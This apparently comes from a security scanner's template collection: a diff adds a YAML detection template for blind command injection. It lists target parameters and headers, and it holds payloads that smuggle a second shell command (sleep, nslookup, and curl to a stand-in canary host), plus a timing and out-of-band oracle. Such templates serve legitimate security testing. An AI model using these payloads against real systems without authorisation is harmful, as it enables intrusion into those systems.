@@ -1,0 +1,50 @@
+id: cmdi-blind-oob-timing
+vuln_class: command-injection
+title: Blind command injection confirmed by delay or out-of-band callback
+tech_signature:
+  surface:
+  - cmd
+  - exec
+  - ping
+  - host
+  - ip
+  - domain
+  - dns
+  - target
+  - file
+  backend:
+  - php
+  - node
+  - python
+  - shell
+  - cgi
+injection_points:
+- in: query-param
+  field: cmd|host|ip|domain|target
+- in: json-body
+  field: host|domain|command|target
+- in: header
+  field: User-Agent|X-Forwarded-For
+payloads:
+- ; sleep 5
+- '| sleep 5'
+- $(sleep 5)
+- '& nslookup OOB-CANARY-HOST'
+- ; curl http://OOB-CANARY-HOST/
+mutations:
+- url-encode
+oracle:
+  type: oob-interaction
+  signal: an out-of-band DNS/HTTP hit on the canary host is observed, OR the response
+    is delayed by the injected sleep (~5s) vs a prompt control — both prove the command
+    executed without reflected output
+  detect:
+    oob_callback_received: true
+    delay_seconds: 5
+severity: critical
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: Command Injection/README.md
